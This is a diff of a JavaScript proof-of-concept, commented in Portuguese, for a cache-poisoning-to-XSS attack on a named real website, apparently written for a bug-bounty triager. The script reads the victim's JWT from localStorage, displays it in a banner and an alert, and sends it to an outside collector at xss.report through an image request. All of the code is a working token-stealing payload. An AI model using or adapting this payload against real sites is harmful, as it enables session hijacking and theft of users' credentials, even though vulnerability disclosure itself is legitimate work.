@@ -1,7 +1,8 @@
 /* PoC - cache poisoning XFH -> XSS (brasilescola.uol.com.br)
    Executado como modulo cross-origin a partir do host envenenado.
-   1) mostra um banner visivel com o JWT lido do localStorage (prova visual)
-   2) envia o token ao coletor (xss.report) */
+   1) banner visivel com o JWT lido do localStorage
+   2) alert() com o token (prova interativa para o triager)
+   3) envia o token ao coletor (xss.report) */
 (function () {
   var token = '';
   try {
@@ -17,7 +18,12 @@
   box.textContent = 'XSS executado em ' + location.origin + ' | token (' + token.length + ' chars): ' + token.slice(0, 40) + '...';
   (document.body || document.documentElement).appendChild(box);
 
-  // 2) exfiltracao
+  // 2) alert com o token (visivel para o triager)
+  setTimeout(function () {
+    alert('XSS em ' + location.origin + '\n\nJWT (' + token.length + ' chars):\n' + token);
+  }, 300);
+
+  // 3) exfiltracao
   var img = new Image();
   img.src = 'https://xss.report/c/d4rf?token=' + encodeURIComponent(token) + '&r=' + Math.random();
 
